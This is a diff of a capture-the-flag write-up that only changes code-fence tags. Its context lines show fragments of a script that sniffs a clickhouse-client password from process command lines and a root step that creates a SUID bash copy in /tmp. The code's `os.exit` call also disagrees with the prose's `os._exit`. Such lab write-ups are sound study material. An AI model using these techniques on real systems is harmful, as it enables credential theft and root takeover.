@@ -202,7 +202,7 @@ We read the process’s command line in raw bytes (`rb`). This is wrapped in a `
 A quick filter: we only care about processes that are a `clickhouse-client` **and** carry `--password`. This avoids running the regex against every process on the system and keeps the loop fast, speed matters here (see below).
 If the pattern matches, `m.group(1)` is the captured password (as bytes); `.decode()` turns it into text. We write it to `/tmp/.chpw` so we don’t lose it, print it, and call `os._exit(0)` to kill this sniffer immediately, its job is done.
 
-```python3
+```python
 #!/usr/bin/env python3
 
 import os, re
@@ -223,7 +223,7 @@ while True:
                     print('[+] PASSWORD: ', m.group(1).decode())
                     os.exit(0)
         except: pass
-````
+```
 
 ![](/assets/machines/stream/pasted-image-20261016124111.webp)
 
@@ -247,7 +247,7 @@ This is the actual exploit, and it runs **as root** because the drainer runs as 
 1. Copies `/bin/bash` to `/tmp/rootshell`, the copy is **owned by root** (the user running it).
 2. `chmod 4777` sets the **SUID bit** (`4`) plus rwx for everyone. The SUID bit means: _when any user executes this binary, it runs with the privileges of its owner_, root. So we now have a root-owned bash with SUID that any user can run.
 
-```python3
+```python
 import sys, os
 
 raw = sys.stdin.buffer.read()
